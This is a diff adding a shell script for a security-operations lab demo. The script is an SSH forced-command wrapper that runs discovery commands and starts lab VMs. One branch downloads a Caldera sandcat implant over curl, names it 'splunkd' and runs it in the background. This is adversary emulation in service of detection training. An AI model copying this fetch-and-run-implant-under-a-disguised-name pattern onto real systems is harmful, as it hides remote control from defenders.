@@ -1,0 +1,77 @@
+#!/bin/sh
+# Started by the console's demo button through the demo SSH key, which each VM limits to this script (a `command=`
+# option in authorized_keys). sshd passes what the console asked for in SSH_ORIGINAL_COMMAND, and only the exact
+# words below do anything; anything else is refused. The same file is installed on all three VMs, and each VM only
+# ever gets the words that make sense for it. Install: docs/demo-mode.md.
+#
+#   (nothing)         the five fixed reconnaissance commands          soc-victim
+#   agent             start a fresh Caldera agent                     soc-victim
+#   prepare-victim    run the victim's start script in the background soc-victim
+#   status-victim     are auditd and filebeat running?                soc-victim
+#   prepare-siem      run the SIEM's start script in the background   soc-siem
+#   prepare-attacker  run the attacker's start script in the background  soc-attacker
+#
+# The long jobs (Splunk needs up to 15 minutes on a cold start) run in the background and write to
+# ~/demo-prepare.log; the console watches from outside for the lab to become ready.
+
+cmd="${SSH_ORIGINAL_COMMAND:-}"
+
+launch() {
+    dir=""
+    for d in "$HOME/SOC_Automation_Bot/scripts/lab" "$HOME/lab"; do
+        [ -f "$d/lib.sh" ] && [ -f "$d/$1" ] && dir="$d" && break
+    done
+    if [ -z "$dir" ]; then
+        echo "start script $1 not found" >&2
+        exit 1
+    fi
+    cd "$HOME" || exit 1
+    setsid nohup bash "$dir/$1" > "$HOME/demo-prepare.log" 2>&1 < /dev/null &
+    echo "started $1"
+}
+
+case "$cmd" in
+    "" | /usr/local/sbin/soc-demo-run)
+        # Three techniques (T1033 who am I, T1082 system information, T1016 network configuration): what the
+        # "Discovery burst" alert counts inside one ten-minute slot. auditd records each as its own EXECVE event.
+        whoami
+        id
+        uname -a
+        hostname
+        ip a
+        ;;
+    agent)
+        # The Caldera address and group are fixed here, not taken from the caller.
+        server="http://192.168.56.30:8888"
+        group="red"
+        # Replace an agent this login started; an agent started by root (start-victim.sh) is left alone and reused.
+        pkill -u "$(id -u)" -f "splunkd -server" >/dev/null 2>&1
+        sleep 1
+        if pgrep -f "splunkd -server" >/dev/null 2>&1; then
+            echo "an agent started by root is already running; using it"
+            exit 0
+        fi
+        cd "$HOME" || exit 1
+        if [ ! -x ./splunkd ]; then
+            curl -s -X POST -H "file:sandcat.go" -H "platform:linux" "$server/file/download" > ./splunkd || exit 1
+            chmod +x ./splunkd
+        fi
+        setsid nohup ./splunkd -server "$server" -group "$group" -v > "$HOME/agent.log" 2>&1 < /dev/null &
+        echo "agent started"
+        ;;
+    prepare-siem)     launch start-siem.sh ;;
+    prepare-attacker) launch start-attacker.sh ;;
+    prepare-victim)   export SOC_SKIP_AGENT=1; launch start-victim.sh ;;
+    status-victim)
+        if systemctl is-active --quiet auditd && systemctl is-active --quiet filebeat; then
+            echo "auditd and filebeat are running"
+        else
+            echo "auditd or filebeat is not running yet"
+            exit 1
+        fi
+        ;;
+    *)
+        echo "unknown request" >&2
+        exit 2
+        ;;
+esac
